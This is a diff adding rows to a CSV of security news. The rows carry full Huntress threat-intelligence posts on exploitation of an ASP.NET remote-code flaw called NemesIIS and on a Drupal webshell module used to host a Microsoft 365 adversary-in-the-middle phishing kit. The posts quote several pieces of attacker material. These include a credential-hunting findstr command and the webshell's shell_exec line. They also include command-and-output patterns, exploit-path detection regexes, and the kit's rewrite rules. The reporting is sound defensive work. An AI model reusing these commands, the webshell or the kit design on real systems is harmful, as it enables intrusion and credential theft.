@@ -1,4 +1,959 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+f24b2b605d6b,747ae08aa600,2026-12-09 14:30 UTC,Vulnerabilities & Patching,Huntress,Huntress Blog,Vulnerability Management; Threat Intelligence; Endpoint Security; Server & Workload Protection,Article,Exploitation of NemesIIS (CVE-2026-142748) Targets IIS Servers Running ASP.NET,https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet,"Background On December 8, Microsoft released fixes for a critical remote code execution vulnerability dubbed NemesIIS (CVE-2026-142748) impacting some websites running on the...","Acknowledgements: Special thanks to Mark O'Halloran, Olly Maxwell, Amelia Casley, Dray Agha, Harry Godridge, Jamie Dumas, Sam Proudfoot, Susannah Matt, Ethan Williams, Andrew Schwartz, and the entire Huntress SOC team for their contributions to this investigation and write-up.
+
+Background
+
+On December 8, Microsoft released fixes for a critical remote code execution vulnerability dubbed NemesIIS (CVE-2026-142748) impacting some websites running on the Microsoft IIS and .NET Framework.
+
+The flaw stems from a code-injection vulnerability in the ASP.NET dynamic compilation pipeline. Under certain conditions, attackers can exploit the flaw via a specially crafted HTTP request path that can inject attacker-controlled code into source generated during ASP.NET's dynamic compilation, leading to RCE.
+
+Per Microsoft guidance, customers should install the latest .NET Framework security update on servers hosting their ASP.NET applications and restart those servers, or update third-party ASP.NET applications to a version that includes the fix, as applicable.
+
+On December 9, Huntress observed exploitation of NemesIIS against multiple IIS servers, including requests that ran commands on the server. The first request in one of the incidents we analyzed matched the public example payload apart from its marker value.
+
+Other researchers across the industry have also reported exploitation in the wild. This post covers what the flaw is, what the attacks look like in IIS logs and on the endpoint, and what defenders can do to protect their organizations.
+
+Update 12/9 @ 12pm ET
+
+As of December 9 at 16:37 UTC, we have seen over 532 servers in about 465 organizations (under 352 partners) impacted by exploitation activity.
+
+Our SOC is continuing to investigate these incidents. We have seen an array of post-exploitation activity, including enumeration commands, cryptominers, privilege escalation tools, credential harvesting, and webshells.
+
+Across several incidents, we are also seeing threat actors deploy the NukeRAT open source Red Team command-and-control (C2) framework from kaquanhao.oss-cn-hongkong[.]aliyuncs[.]com.
+
+In one incident, we observed a threat actor running commands to download and execute a .bat file which then attempted to install and run the well-known cryptominer XMRig.
+
+In another incident, we observed threat actors using certutil.exe to fetch GodPotato-NET4.exe from GitHub and save it as C:\Windows\Temp\gp.exe. GodPotato is a Windows privilege escalation tool that lets an attacker with existing service-level account privileges to elevate to SYSTEM.
+
+Figure 1a: Threat actors attempting to deploy a privilege escalation tool post-exploitation
+
+We are also seeing explicit targeting of and searching for cloud credentials and secrets (specifically AWS), as seen in the following command seen in one incident:
+
+""cmd.exe"" /c findstr /si /i /m ""connectionString AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY machineKey EncryptionKey DecryptionKey DATABASE_URL"" C:\inetpub\wwwroot\*
+
+Huntress is continuing to investigate the widespread exploitation of CVE-2026-142748 and will update this post with further TTPs, IoCs, and information.
+
+What Is NemesIIS (CVE-2026-142748)?
+
+What do we know about this threat? NemesIIS (CVE-2026-142748) is a code-injection flaw (CWE-94) in classic ASP.NET on the .NET Framework, with a CVSS score of 9.8. Adam Kues of Searchlight Cyber reported it to Microsoft on December 2, and Microsoft shipped the fix on December 8. An unauthenticated attacker can run code with one crafted HTTP request, and the code runs as the account of the application pool. The details are public: VulnCheck published a root-cause analysis with a basic proof of concept on December 8, and Searchlight published its full write-up on December 9. Microsoft rates exploitation ""more likely"".
+
+What does NemesIIS affect? Classic ASP.NET on the .NET Framework on Windows Server 2012 to 2025; ASP.NET Core is not affected. CERT-SE lists .NET Framework 3.5, 4.6.2, 4.7 to 4.7.2 and 4.8 to 4.8.1. Because the flaw is in the platform, any website hosted on a vulnerable server is in scope, not one particular application. Reports name Exchange (Outlook on the web), RD Web Access, WSUS and Citrix portals among the exposed products, and say the code runs as SYSTEM or NETWORK SERVICE depending on how the application pool is set up. Reports also say the exploit needs legacy path handling, which is on for a default web.config and for applications that target a framework older than 4.6.2.
+
+How does it work, at a high level? ASP.NET turns a page into program code the first time someone asks for it, and writes the page's file name into that code as a comment. The file name comes from the request path and is not escaped, so certain Unicode characters can end the comment and add the attacker's own code. Two further details let the request through: a path longer than 259 characters skips the framework's check for suspicious paths, and a compressed .aspx file under WinSxS has no language declaration, so ASP.NET compiles it as VB.NET. The injected code runs in a type initializer, before the framework raises the error the request ends with. Think of it like a visitors' book that prints whatever name you write, including a line that closes the page and opens a new one.
+
+Figure 1: Process tree execution for an incident stemming from CVE-2026-142748 exploitation
+
+What Is the Risk to Your Business?
+
+You can be exposed without hosting a public website. Because this flaw sits in Windows' built-in web server stack, everyday tools like Microsoft Exchange email portals, SharePoint, remote desktop portals, and older internal apps are affected if they can be reached from the internet.
+
+Attackers don't need a password or a phishing click. Anyone on the internet can send a single malicious request to take control of a vulnerable server, then use that access to move deeper into your network.
+
+Early scanning rarely stays harmless. Right now, most of what we see is attackers checking which servers are vulnerable. That is normal and it usually doesn't take long before those same actors (or people they sell access to) come back to steal data or deploy ransomware.
+
+Huntress Observations
+
+The Huntress SOC observed exploitation starting on December 9 and reaching approximately 400 IIS servers across our telemetry. The requests came from several source addresses, some of which hit more than one server, and some servers saw no overlap with others. We do not attribute the activity to a named actor.
+
+Huntress is quickly detecting and shutting down incidents that stem from CVE-2026-142748. We are working with our partners that have vulnerable servers to make sure that they patch.
+
+Different payload shapes
+
+Across the incidents we responded to, the servers received three different shapes of the same exploit:
+
+Shape
+
+What it does
+
+What you see
+
+Marker and direct process start
+
+Seen on one endpoint: starts with the public example payload and its harmless response header, then starts whoami.exe and HOSTNAME.EXE directly
+
+The worker starts the tool with no cmd.exe in between
+
+Two-request loader
+
+A POST runs a command, and a GET reads the output file back into the response; each request path carries a random token
+
+""C:\Windows\System32\cmd.exe"" /c [command] > C:\Windows\TEMP\o_[6 characters].txt 2>&1 under w3wp.exe
+
+One-request check
+
+A single request runs cmd /c echo NEMESIIS-RCE:[token] ... & whoami and writes the output into the HTTP response
+
+A bare cmd /c echo NEMESIIS-RCE:... and whoami.exe under w3wp.exe; the marker is split in the URL but intact in the process command line
+
+The compiler footprint
+
+Compiling the injected page means running the VB compiler. In the process data we hold, the IIS worker started vbc.exe twice for each compile: 182 processes for 91 compile events. Requests that the server rejected, for example with a 404, produced no compile. Response time is not a reliable stand-in for that count: one log splits cleanly into fast rejections and slow compiles, while on other servers compiled requests finished in under a second.
+
+Status codes mislead
+
+One thing we observed across incidents is that HTTP status codes don't reliably tell whether an exploit worked. In one log, 66 of 128 exploit requests returned 500 errors and 47 returned HTTP 200 responses. Of the 21 slow 500s, 20 lacked a declaration the payload needs, which points to compile failures rather than successful runs. The reverse also appears: payloads that compiled but did not start the process they tried to start. A 404 error can also mislead. Three requests with one command payload arrived within a second and differed only in the WinSxS component folder: two returned 404 and the third returned 200. The folder that works depends on the server's build, so a 404 or 400 on a crafted path does not by itself show that a server is patched.
+
+Post-Compromise Activity
+
+The commands we confirmed were discovery or checks: whoami, hostname, ipconfig, tasklist, netstat -ano, net user, route print and a short arithmetic test of the run-and-read-back path. We saw no staging beyond the o_ output files, and no lateral movement, credential access, or data theft in the data we hold. Payload requests arrived over both HTTPS and plain HTTP, so exposure is not limited to port 443.
+
+Proof of Concept
+
+A proof of concept for CVE-2026-142748 is already public. VulnCheck's root-cause analysis includes a basic proof of concept, and Searchlight's write-up describes the exploit in full. The activity we observed followed the structure of the public example.
+
+Mitigation Guidance
+
+1. Patch and restart (in priority order)
+
+Applying Microsoft's December 8, 2026 .NET Framework security update is the primary fix. Start with internet-facing IIS servers first (checking both port 443 and port 80), including Exchange, SharePoint, RD Web Access, Citrix portals, and WSUS, then move to internal servers to block lateral movement.
+
+The reboot matters. Do not trust an RMM or patch tool that reports the update as ""installed"" while a reboot is still pending. Until the server restarts, the vulnerable .NET Framework components remain in memory.
+
+Verify the build. After restarting, confirm the installed .NET Framework version against Microsoft's Security Update Guide. Do not rely on a 404 response to a crafted path as proof that a server is safe.
+
+Check for unused IIS roles. If a server has the IIS role turned on by default and isn't actively hosting an application, stop or disable it (W3SVC) so it's off your plate.
+
+Patch iis2bleed at the same time. A separate http.sys flaw, CVE-2026-145705 (""iis2bleed""), can leak the ASP.NET machine key and is fixed in Microsoft's December cumulative update. This involves a different component and different patch, so make sure you install both. We have not seen it used in this activity.
+
+2. If you can't patch today
+
+If a legacy application or change freeze keeps you from patching immediately, use these short-term steps to reduce your exposure:
+
+Restrict direct internet access. Move exposed admin portals (like RD Web Access or WSUS) behind a VPN or an IP allowlist where possible.
+
+Check your WAF. Akamai, Cloudflare, and Microsoft (Azure WAF custom rules) have rules available to block known exploitation patterns. Treat these as temporary cover, not a replacement for patching.
+
+Disable legacy path handling. Where compatible, disable legacy path handling in web.config or configure the app to target .NET Framework 4.6.2 or later. Test this first, as changing framework targets can break older applications.
+
+3. Other priorities
+
+Limit the blast radius. The injected code inherits the application pool's account, so run pools with the least privilege they need. Avoid changing those mid-incident, as it can break production apps.
+
+Hunt for exploitation. In the IIS log, look for:
+
+A path containing a curly or full-width double quotation mark followed by ,1), together with a Unicode line separator; Corelight's detections and Akamai's rule use the same characters.
+
+A literal question mark inside the logged path, or a query string such as x, and many /.../ segments before a Windows/WinSxS/.../default.aspx path
+
+Several requests within a second with the same payload and different WinSxS component folder names, typically 404 then 200.
+
+GET paths that name an o_[6 characters].txt file, payload requests with no User-Agent, and padding-only paths of 250 to 298 characters.
+
+Do not rely on status code or response time.
+
+On the endpoint, look for:
+
+w3wp.exe starting vbc.exe in pairs.
+
+w3wp.exe starting cmd.exe with output redirected to C:\Windows\TEMP\o_[6 characters].txt, or a bare cmd /c echo NEMESIIS-RCE:... & whoami, with whoami.exe, ipconfig.exe, tasklist.exe, NETSTAT.EXE, net.exe and ROUTE.EXE beneath it.
+
+whoami.exe or HOSTNAME.EXE as a direct child of w3wp.exe.
+
+set /a arithmetic on an 8-digit number minus 1 (e.g. set /a 12345678-1)
+
+4. What to do if you find signs of compromise
+
+Patching closes the vulnerability, but it will not kick out an attacker who already ran commands on the server. If your logs or endpoint tools show signs of exploitation, treat the host as compromised:
+
+Isolate the server before rebooting. Disconnect it from the network first so you stop any follow-on activity without wiping volatile evidence or running processes.
+
+Preserve artifacts. Save copies of your IIS logs and any C:\Windows\TEMP\o_[6 characters].txt files before cleaning them up so you can see what commands were actually run.
+
+Check for persistence. Look for unexpected .aspx or script files (web shells) in your webroot directories, newly created local or domain accounts, unfamiliar scheduled tasks, and recently installed IIS modules.
+
+Rotate credentials and machine keys. Reset passwords for the IIS application pool account and any service accounts used by the hosted app. If you confirm compromise (or if the server was also missing the iis2bleed patch), regenerate your ASP.NET machine keys in IIS Manager or web.config so an attacker cannot reuse stolen keys after you patch.
+
+Patch, rebuild if needed, and verify. If you find anything beyond basic discovery commands, rebuilding the server from a known-good backup is safer than trying to clean it in place. Either way, apply the December 8 .NET Framework update and the December cumulative update before putting the server back online.
+
+Indicators of Compromise (IOCs)
+
+Note: Across these incidents, we also identified a large and constantly changing set of IP addresses. We have left this list out of the IoC table as it would quickly become outdated.
+
+Item
+
+Description
+
+/:"",1)
+
+Start of the request path in every NemesIIS exploit request we analyzed: a colon, a right double quotation mark (U+201D) and ,1). Regex: ^/:"",1\)
+
+Shared+Sub+New … HttpContext.Current.Response
+
+Visual Basic initializer and response object in the injected code, visible in the logged request path (IIS logs spaces as +). Regex: Shared[+\s]Sub[+\s]New.*HttpContext\.Current\.Response
+
+Sub+R(__ctrl) #Const+P=1 #EndIf
+
+Wrapper tail of the exploit payload in the logged request path. Regex: Sub[+\s]R\(__ctrl\)[+\s]#Const[+\s]P=1[+\s]#EndIf
+
+/.../ (7 or 8 times) then Windows/WinSxS/…aspnet_webadmin_b03f5f7f11d50a3a…/default.aspx
+
+Run of dot segments leading to the compressed ASP.NET WebAdmin page under WinSxS. The version suffix of the folder changes with the operating system build, so match the constant parts. Regex: (/\.\.\.){7,8}/Windows/WinSxS/[^/]*aspnet_webadmin_b03f5f7f11d50a3a[^/]*/default\.aspx
+
+""C:\Windows\System32\cmd.exe"" /c [command] > C:\Windows\TEMP\o_[6 characters].txt 2>&1
+
+Command line of the run-and-read-back loader, started by w3wp.exe, which redirects command output into a randomly named file in the Windows temp folder. Not on every endpoint, but seen across many. Regex: ""C:\\Windows\\System32\\cmd\.exe"" /c .+ > C:\\Windows\\TEMP\\o_[a-z0-9]{6}\.txt 2>&1
+
+C:\Windows\TEMP\o_[a-z0-9]{6}.txt
+
+Command output file created by the loader and read back through a web request; the same file name appears in the IIS log read-back path. Not on every endpoint, but seen across many. Regex: C:\\Windows\\TEMP\\o_[a-z0-9]{6}\.txt for the file path, or o_[a-z0-9]{6}\.txt for the IIS log.
+
+set /a {8 digit number}-1
+
+Arithmetic operation to display to the Threat actor command execution (e.g. set /a 12345678-1)
+
+kaquanhao.oss-cn-hongkong[.]aliyuncs[.]com
+
+Download host used to deliver NukeRAT, an open-source Red Team C2 framework, in multiple incidents."
+14b7be700ad7,14b7be700ad7,2026-12-09 14:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,File Security; Email and Collaboration Security; Server & Workload Protection; Endpoint Security,Article,Drupal Webshell Attack Builds a Microsoft 365 Phishing Page,https://www.huntress.com/blog/drupal-webshell-attack,"Background An attacker with a valid Drupal administrator login installed a webshell via a disguised module, and within about eight and a half minutes of the first command,...","Background
+
+An attacker with a valid Drupal administrator login installed a webshell via a disguised module, and within about eight and a half minutes of the first command, deployed a custom Microsoft 365 phishing proxy on the victim's own domain.
+
+The webshell and the phishing kit were two halves of one operation: The shell supplied access, secrets, a tunnel, and a map of the internal network. The kit turned the victim's trusted website into the phishing page.
+
+Drupal is a popular PHP-based, open-source CMS for building websites. You can customize and expand its capabilities by installing modules, which are add-on code bundles that execute on web servers. In this case, an attacker with admin credentials abused this feature by installing a controller with a webshell that turns URL parameters into shell commands.
+
+Technical Details
+
+On 16 November 2026, Huntress detected malicious activity on a Linux web server running Drupal, after web server worker processes began launching shell, curl, and python3 commands. An initial alert showed enumeration on the host, and about a minute and a half later, files for a Microsoft 365 phishing page were being dropped onto the same server. The attacker did not need to stand up a lookalike domain, as the phishing page was hosted on the victim's own website.
+
+Figure 1: Attack chain from initial Drupal login to the AitM phishing page stood up on the victim's legitimate website
+
+Initial access: fingerprinting, then a valid administrator login
+
+Prior to the unauthorized login, the attacker scanned the victim's Drupal installation from three different IP addresses:
+
+185.158.138[.]61, the address that would later serve as the staging server, scanned the site for 27 minutes. It sent 14,197 requests for more than 5,000 different paths, with 911 different user agents and no user agent at all on 2,960 requests. The scan targeted many products, including WordPress, Drupal, Jenkins, JBoss, and Axis, and about 85% of its requests were answered with 404 or 400 responses.
+
+176.62.228[.]75, the address from which the attacker would later log in, requested Drupal core files such as core/CHANGELOG.txt and core/install.php, and .info.yml files for modules. Out of 136 module requests, 29 answered with code 200.
+
+87.249.157[.]194, which would later issue 64 of the 92 webshell commands, asked for module .info.yml files with 507 requests. 87 were answered with code 200.
+
+A module's .info.yml file shows which modules, and which versions, a Drupal site runs.
+
+The login came after three failures from the same IP address, Drupal answered with a 303 redirect, meaning successful authentication, and the account went on to use the module installer, an action that requires administrator rights. We are unable to determine how the attacker obtained the credential.
+
+The webshell: a backdoor disguised as a metrics collection module
+
+Installing a module is a normal administrator action in Drupal, so the logs show the attacker's code arriving through the site's own installer, not through an exploit. The account first requested /devel/php and /devel, where the Devel module's PHP execution page lives, and both returned 404. The account then submitted the module installer twice and enabled the malicious module.
+
+Named edge_metrics, the module's description claims it ""provides lightweight edge metric collection endpoints."" It registers one route, /edge-metrics/run, and asks only for the ""access content"" permission, so a user does not need to log in.
+
+The webshell is the controller that route points to: edge_metrics/src/Controller/EdgeMetricsController.php. It takes a URL parameter called c, passes it to PHP's shell_exec, and prints the output into the page. The package also contains a 55-byte stub that contains only a comment, named .module likely in an attempt to make it appear to be a complete module.
+
+The core of the module's controller (two lines of the file):
+
+$arg = \Drupal::request()->query->get('c', 'id'); $out = @shell_exec($arg . ' 2>&1');
+
+The output is HTML-escaped and wrapped in <pre> HTML tags, so every command result comes back as readable text inside the normal Drupal page, and standard error is folded in. The controller has no secret key and no IP check, and it writes no log of its own, so anyone tasking it can execute commands. Every command is a plain GET request with the command in the URL, and logs capture all commands executed.
+
+From a web request to a process on the endpoint
+
+The first command arrived 15 seconds after the module was enabled.
+
+All 92 commands we observed took the same route:
+
+The attacker sends a GET request to /edge-metrics/run?c=<command> over HTTPS.
+
+The web server hands the request to a PHP-FPM worker process, which runs Drupal.
+
+Drupal's router matches the path to the webshell controller, EdgeMetricsController.php, and the permission check passes for any visitor.
+
+The controller calls shell_exec, which starts sh -c ""<command> 2>&1"" as a child of the worker, under the worker's own account, ubuntu.
+
+The shell starts the programs the attacker asked for, such as curl or python3, which EDR records as children of php-fpm.
+
+The output is returned to the HTML page, where the attacker can read the responses.
+
+The process tree command lines confirm the link between web server logs and process execution. The kit-drop command in the nginx log ends with md5sum $D/index.php, while process execution shows it ending with md5sum $D/index.php 2>&1; ""2>&1"" is the suffix the controller appends to every command.No other file in the set we analysed executes commands: neither the probe nor the phishing kit contains a web command-execution function.
+
+Four IP addresses and their jobs
+
+The logs show 92 successful webshell requests. The nginx log records a request when it finishes, so the process start times for the same commands are a second or two earlier.
+
+The other side of the same activity showed up in EDR telemetry as a php-fpm worker spawning sh, which in turn launched curl and python3 as the user ubuntu.
+
+IP address
+
+Commands run
+
+Activity
+
+176.62.228[.]75
+
+20
+
+Logged in and installed the module, then read server configuration and secrets.
+
+185.158.138[.]61
+
+1
+
+A single id test; the same address had scanned the site and hosted the staged server
+
+191.243.36[.]45
+
+7
+
+Checked PHP, placed the probe, deployed the kit, later replaced it, and tested it.
+
+87.249.157[.]194
+
+64
+
+Network and cloud recon, tunnel, scanner, secrets and database hunting.
+
+Table 1: Webshell requests by source address
+
+The split is visible in the logs. The first 20 commands, from the address that had logged in, carried a bare Mozilla/5.0 user agent. Every one of the remaining 72 used curl/8.5.0, from three other addresses, working in parallel on separate jobs.
+
+The first three minutes: reading the server's secrets
+
+The first commands ran id and uname -a, listed the web roots, and read Drupal's settings.php, which holds database details. A second command filtered the same file for hash_salt, smtp, secret, tenant, client_id, and oauth.
+
+The attacker then dumped the environment of the first process on the machine, searched PHP-FPM and nginx configuration for DB_ variables, listed admin rights with sudo -n -l, and repeated the environment search with sudo. Those are the usual places a PHP application keeps its secrets, including the settings file, environment variables, and web server configuration.
+
+Preparing the ground for phishing
+
+A capability check. One of the IP addresses printed the PHP version and checked that the curl_init function exists. The phishing kit relies on PHP's curl, so the check comes before the kit does.
+
+Cloud metadata. Three of the commands executed work through the AWS instance metadata service. The first asked for the instance ID, the attached role name, the instance identity document, and the user data, and requested a session token. The second repeated the queries using that token. The third asked for the role's credentials by name.
+
+Figure 2: Huntress EDR shows curl requesting the metadata service's security-credentials path.
+
+Connectivity check. In the same minute, a shell ran curl against the staging server on port 39101 and then against a public IP-echo service (hxxp://ifconfig[.]me/ip), which returned the caller's public address.
+
+Figure 3: EDR shows sh testing the route to the staging server and a public IP-echo service.
+
+The probe. Before the kit, the attacker dropped a one-line PHP file called probe_a1b2c3.php that printed the PHP version, the server API in use, the path-info value, and the request URI as the web server reports them. It ran no commands. The kit builds its routes from the request URI, so the file checks what the kit will rely on.
+
+Fetching the probe with sudo curl, the attacker listed the parent directory twice, created a new directory (/docshare-8f31c2), and requested the file over HTTP. The answer was 200 (success) with 102 bytes.
+
+The probe file (line breaks added for display):
+
+<?php echo ""ok-"".PHP_VERSION.""-"".PHP_SAPI.""-"" .($_SERVER[""PATH_INFO""]??""nopath"").""-"" .($_SERVER[""REQUEST_URI""]??""""); ?>
+
+The tunnel. The next command downloaded a 15.9 MB Go executable from the staging server on port 39101 and made it executable. Fifteen seconds later, it started as a client with a reverse SOCKS proxy request pointing back to the staging server on port 39102. The binary was pulled as chisel from the staging server and renamed to svc-relay-7b3e91 on the victim's machine. Chisel is an open-source TCP/UDP tunneling tool written in Go that creates TCP and UDP tunnels over HTTP and secures them via SSH, primarily used to bypass firewalls and proxy traffic into restricted internal networks.
+
+Scanning the network and hunting for secrets
+
+A short asynchronous TCP connect scanner written with Python's asyncio printed each open host and port with a total at the end into a svc-out-*.log file. The file was downloaded from the staging server as svc-diag-4c8d2f.py, started with setsid nohup so that it kept running, and polled by later commands that print its log.
+
+Target
+
+Ports
+
+What the ports look for
+
+Internal /20
+
+88, 389, 636, 445, 135, 3389, 3268, 5985, 80, 443, 22
+
+Windows domain and remote-access services
+
+Two single hosts
+
+88, 389, 636, 445, 3389, 53; 88, 389, 445, 3389, 80, 443
+
+Targeted checks of specific hosts
+
+Second internal /16
+
+88, 389, 445, 3389, 22
+
+Domain, RDP and SSH
+
+Two hosts
+
+26, 17
+
+Web, application, database and search services
+
+Internal /20
+
+3306, 5432, 6379, 9200, 11211, 27017, 1433, 1521, 389, 88, 636
+
+Databases, caches and directory services
+
+Table 2: Scanner launches
+
+Attackers often use Kerberos, LDAP, SMB, RPC, RDP, and WinRM to find Windows domain controllers and remote access opportunities.
+
+Figure 4: EDR data shows curl downloading the scanner script from the staging server
+
+Figure 5: EDR data shows python3 running the scanner against an internal /20 range with the port list.
+
+The saved output file lists nine open ports across three internal hosts. The launch has no cd, so python3 looked for the script in the web worker's working directory, the site's web root, and failed with a ""No such file"" error. The attacker relaunched it 44 seconds later with the right directory.
+
+Alongside the scans, the attacker searched widely for credentials in the following sources:
+
+Server and application files. settings.php, the environment of the web server and PHP-FPM master processes, web server virtual host files, and cloud-init user data.
+
+History and password files. One command read a MySQL admin password file and the MySQL history, extracted every unique IP address from the shell history, and searched it for ssh, scp, rsync, sftp, mysql -h, mongo, and redis commands.
+
+Cloud keys. A pattern search for access key IDs beginning AKIA across the site, /etc, /home, /root, /opt, and /srv, plus a search for AWS configuration entries.
+
+Microsoft and single sign-on secrets. Searches of the site's code and custom modules for client_secret, the tenant identifier, login.microsoftonline[.]com, sharepoint[.]com, and the names of Microsoft Graph application permissions.
+
+The database. Queries, using the site's own database account, of the Drupal config and key_value tables for names containing secret, OAuth, Azure, SAML, and OpenID. We observed two login attempts to an internal database host as two different administrative accounts, one with a command-line password and one with the MYSQL_PWD variable.
+
+Security agent files. A read of the endpoint agent's configuration and state files.
+
+How the victim ended up hosting a phishing page on their own site
+
+Figure 6: Rendered phishing kit HTML code.
+
+An adversary-in-the-middle (AiTM) kit sat between the victim's site and the real Microsoft sign-in page. A user would see a genuine page on the company's real domain, while the attacker relayed and recorded what passed through.
+
+It started with a shell fetching index.php and htaccess.txt from the staging server into the directory the probe had tested, a new folder inside the site's web root with a document-sharing style name: /docshare-8f31c2. The attacker used a single command to create a hidden, world-writable log folder named .d, and printed a hash of the newly downloaded files to verify the transfer.
+
+Figure 7: EDR shows sh fetching the kit's index.php and htaccess.txt into a new directory.
+
+The htaccess.txt file was saved as .htaccess. Its four lines are Apache rewrite directives: any request in that directory that does not match a real file goes to index.php. The logs confirm this routing worked exactly as intended: Requests to non-existent paths like /ping and fake sign-in URLs successfully returned 200 OK responses from the phishing kit.
+
+This setup also revealed the underlying server architecture. Because nginx natively ignores .htaccess files, the successful rewrite rules suggest that the server was running Apache behind an nginx reverse proxy.
+
+Two additional pieces of evidence support this:
+
+The attacker was observed reading both nginx and Apache site configuration files.
+
+25 out of 26 recorded kit log events showed the client IP address as 127.0.0.1, which confirms the traffic was being handed off to PHP by a local proxy.
+
+Because of this configuration, every path under the /docshare-8f31c2 directory was ultimately handled by a single PHP file.
+
+The kit's .htaccess, with the directory identifier generalised:
+
+RewriteEngine On RewriteBase /docshare-<id>/ RewriteCond %{REQUEST_FILENAME} !-f RewriteRule ^ index.php [L,QSA]
+
+What the file does. The 88-line kit is plain, unobfuscated PHP, and it contains no command-execution function. Its main routes are:
+
+Path under the kit directory
+
+What happens
+
+/
+
+Redirects (302) to the first target's lure page
+
+/s/<6-hex token>
+
+Logs a page open and returns the ""document shared with you"" page, for any six-character hex token.
+
+/o/<6-hex token>
+
+Logs a click, then redirects (302) to a Microsoft sign-in authorisation URL on the kit's own address, with the target's username filled in as a login hint.
+
+/ping
+
+Returns a short version string and the time, a health check for the operator.
+
+/k/<secret>/dump
+
+Returns the whole capture log as JSON, so the operator can collect results from anywhere (this points to the contents of .d/ev.jsonl file).
+
+Anything else
+
+Forwarded to Microsoft's real sign-in host and the reply is returned to the visitor.
+
+Table 3: The kit's routes.
+
+The kit contains five hardcoded targets, each with its own six-character token, so each link is unique and the log shows which link was used.
+
+For everything outside those routes, the kit acts as a transparent relay:
+
+It forwards every request to Microsoft's sign-in host using PHP's curl, with certificate verification switched off, copying the visitor's headers and body.
+
+It rewrites Microsoft hostnames in the replies to its own address, strips the Domain attribute from cookies so they bind to the kit, and drops headers such as Content-Security-Policy, X-Frame-Options, and Strict-Transport-Security.
+
+It injects a small script into every HTML page that rewrites fetch, XMLHttpRequest, and form targets, so that even requests built by Microsoft's own page code go back through the kit.
+
+What it records. Every proxied request is written to .d/ev.jsonl with the request path and query string (up to 2,000 characters), the request body for sign-in and token calls (up to 3,000), the redirect target (up to 600), the visitor's cookies, and the reply body (800 characters, or up to 20,000 when it comes from a token call). The character limits are to avoid letting the log file grow too large during the capture of high-value authentication data.
+
+What it is built to catch. The authorisation URL uses Microsoft's own Office client ID d3590ed6-52b3-4102-aeff-aad2292ab01c, a redirect to Microsoft's native-client page, SharePoint as the resource, and the offline_access scope, to minimize SharePoint login prompts. The attacker doesn't actually use the Microsoft Office app; their phishing kit simply spoofs the request by injecting the first-party client ID (d3590ed6-52b3-4102-aeff-aad2292ab01c) so the malicious login blends perfectly into the victim's standard traffic logs.
+
+The client ID is a well-known first-party value that researchers have documented in token-theft tooling.
+
+The code generation: A successful sign-in generates a redirect containing a one-time authorization code, originally destined for a Microsoft host.
+
+The interception: The kit dynamically rewrites this redirect to its own address.
+
+The capture: The victim's browser is tricked into handing the code directly to the kit, which logs the path and query string.
+
+The evasion: Because of how this rewrite is handled, the request for the redirect never appears in the standard nginx logs.
+
+The victim completes the genuine sign-in, including any MFA prompt, so the kit has no MFA step to bypass. The goal is to collect the token that the sign-in produces.
+
+Why the victim's own domain. A link to https://<victim-domain>/docshare-<id>/s/<token> features the domain the victim's staff already know and trust, with a valid certificate already in place..
+
+Review and replacement. The attacker listed the kit directory and searched the kit for secrets and tenant strings. Six seconds later, they printed the first 45 lines of index.php and the last 3,000 characters of the capture log, downloaded a fresh copy as index.php.new, moved it over index.php, and printed a hash. Replacing the index.php file suggests a file update; this could be where the hardcoded credentials were initially inserted.
+
+Other observed activity
+
+The kit's log includes 26 events: two page opens, one click, and 23 proxied requests, all answered successfully. Twenty-five of them recorded the client address as 127.0.0.1, the local proxy in front of PHP, and the nginx log attributes all 26 kit requests to a single external address, the attacker's IP that issued the command to fetch the kit. Both lure opens came from curl/8.5.0, the same client that sent 72 of the webshell requests.
+
+The attacker also queried Microsoft's account-existence endpoint 21 times for 20 usernames. Three of the five hardcoded targets came back as existing and two as not existing, and made-up or incorrectly guessed control names came back as not existing. Result codes as 0 for an existing account and 1 for a missing one. A single test sign-in was also submitted from the attacker s own address 191.243.36[.]45, using what appears to be a made-up username.A total of 13 IP addresses fetched the /k/<secret>/dump path from the contents of .d/ev.jsonl file. The first one was the address that placed the probe, and dropped and tested the phishing kit. The remaining 12 IP addresses fetched it roughly every 17 seconds, most likely a rotating pool controlled by the attacker.
+
+Mitigation
+
+A Drupal administrator account is as powerful as shell access, because installing a module runs the attacker's code on the server. By locking down administrator accounts, turning off module installation and risky PHP functions in production, and watching for web workers that launch shells, teams can break this chain at several points.
+
+Protect administrator accounts. The way in was an administrator login. Require multi-factor authentication (MFA) for all Drupal administrators, restrict the admin interface by IP address or VPN where possible, and review administrator logins you do not recognise.
+
+Block module installation in production. Production sites rarely need to install modules through the web interface. Drupal has a setting that turns off the authorize-style update and install operations. Disable it and deploy code through a controlled pipeline.
+
+Make shell_exec unavailable. The entire webshell rests on a single PHP function. Add shell_exec and related functions to disable_functions in php.ini unless an application genuinely needs them.
+
+Do not run the web application as a powerful user. The processes here ran as the ubuntu user, and 37 of the 92 commands used sudo. Run PHP as a low-privilege account and remove its sudo rights.
+
+Keep PHP and Drupal supported. The EDR process names show PHP 7.0 FPM (php-fpm7.0), a release line that no longer receives security fixes. No vulnerability in it is shown to have been used here.
+
+Keep secrets out of the web worker's reach. The attacker read secrets from settings.php, process environments, web server configuration, shell history, and a password file in the home directory. Use a secrets manager or tightly permissioned files, and clear history files that contain credentials.
+
+Harden the cloud metadata service. Require the token-based version of the metadata service and limit which processes can reach it. The queries here came from inside a web worker.
+
+Restrict outbound traffic. The server fetched a tunnel binary, a scanner, a probe, and the phishing kit from an external host. A web server rarely needs to make arbitrary outbound HTTP requests.
+
+Indicators of Compromise (IOCs)
+
+Item
+
+Description
+
+185.158.138[.]61
+
+Staging server hosting the malicious files and the target of the tunnel client on port 39102.
+
+87.249.157[.]194
+
+Module fingerprinting before the login, then 64 of 92 webshell requests
+
+191.243.36[.]45
+
+Address that placed the probe, dropped, and tested the phishing kit.
+
+176.62.228[.]75
+
+Drupal fingerprinting, then the administrator login and module install.
+
+188.75.131[.]212,
+
+194.36.247[.]72,
+
+94.41.172[.]145,
+
+45.140.95[.]100,
+
+84.245.108[.]83,
+
+5.34.137[.]24,
+
+109.120.37[.]30,
+
+193.86.97[.]87,
+
+62.182.112[.]119,
+
+185.160.21[.]61,
+
+91.103.248[.]111,
+
+190.47.106[.]10
+
+12 additional IP addresses that fetched the /k/<secret>/dump path.
+
+curl/8.5.0
+
